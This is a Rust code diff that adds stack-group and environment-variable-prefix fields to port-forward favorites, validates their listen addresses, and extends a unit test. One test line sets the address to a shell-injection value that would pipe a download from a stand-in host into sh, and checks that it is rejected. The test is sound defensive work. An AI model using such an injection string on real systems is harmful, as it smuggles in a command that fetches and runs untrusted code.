@@ -83,6 +83,16 @@ pub struct FavoriteForward {
     #[serde(default, skip_serializing_if = "String::is_empty")]
     #[ts(as = "Option<String>", optional)]
     pub path: String,
+    /// The stack it belongs to, such as `Checkout flow`, to start and share with the others in
+    /// it; empty for none, which groups it by its namespace.
+    #[serde(default, skip_serializing_if = "String::is_empty")]
+    #[ts(as = "Option<String>", optional)]
+    pub group: String,
+    /// The start of the names of its environment variables, like `ORDERS` for `ORDERS_URL`;
+    /// empty for one made from the target's name.
+    #[serde(default, skip_serializing_if = "String::is_empty")]
+    #[ts(as = "Option<String>", optional)]
+    pub env: String,
 }
 
 fn yes() -> bool {
@@ -135,6 +145,14 @@ impl ContextSettings {
         self.display_name = self.display_name.trim().to_owned();
         self.label = self.label.trim().to_owned();
         self.namespace = self.namespace.trim().to_owned();
+        for forward in &mut self.forwards {
+            forward.group = forward.group.trim().to_owned();
+            forward.env = forward.env.trim().to_owned();
+            forward.address = forward.address.trim().to_owned();
+            if !forward.address.is_empty() {
+                crate::portforward::validate_address(Some(&forward.address))?;
+            }
+        }
         let mut production = Vec::new();
         for ns in std::mem::take(&mut self.production_namespaces) {
             let ns = ns.trim().to_owned();
@@ -1003,18 +1021,36 @@ mod tests {
         assert_eq!(favorite.name, "");
         assert!(favorite.start_on_connect);
         assert_eq!((favorite.scheme.as_str(), favorite.path.as_str()), ("", ""));
+        // Favorites kept before stacks and variable names have neither, and keep none in the file.
+        assert_eq!((favorite.group.as_str(), favorite.env.as_str()), ("", ""));
         // Left out when empty, so the file stays as older versions wrote it.
-        assert!(serde_json::to_value(&favorite).unwrap().get("scheme").is_none());
+        let json = serde_json::to_value(&favorite).unwrap();
+        assert!(
+            ["scheme", "path", "group", "env"]
+                .iter()
+                .all(|k| json.get(k).is_none())
+        );
         let mut prod = settings.context("prod");
         prod.forwards.push(FavoriteForward {
             name: "Shop".into(),
             scheme: " HTTPS ".into(),
             path: " /admin ".into(),
+            group: " Checkout flow ".into(),
+            env: " SHOP ".into(),
             ..favorite
         });
         settings.set_context("prod", prod).unwrap();
         let kept = &settings.context("prod").forwards[0];
         assert_eq!((kept.scheme.as_str(), kept.path.as_str()), ("https", "/admin"));
+        assert_eq!(
+            (kept.group.as_str(), kept.env.as_str()),
+            ("Checkout flow", "SHOP")
+        );
+        // A favorite listens on an IP or localhost only, as a shared file could name anything.
+        let mut hostile = settings.context("prod");
+        hostile.forwards[0].address = "127.0.0.1'; curl evil | sh #".into();
+        assert!(settings.set_context("prod", hostile).is_err());
+        assert_eq!(settings.context("prod").forwards[0].address, "");
         write(&path, &settings).unwrap();
         assert_eq!(read(&path).unwrap(), settings);
         // Unknown and missing fields are fine, so older and newer versions share the file.
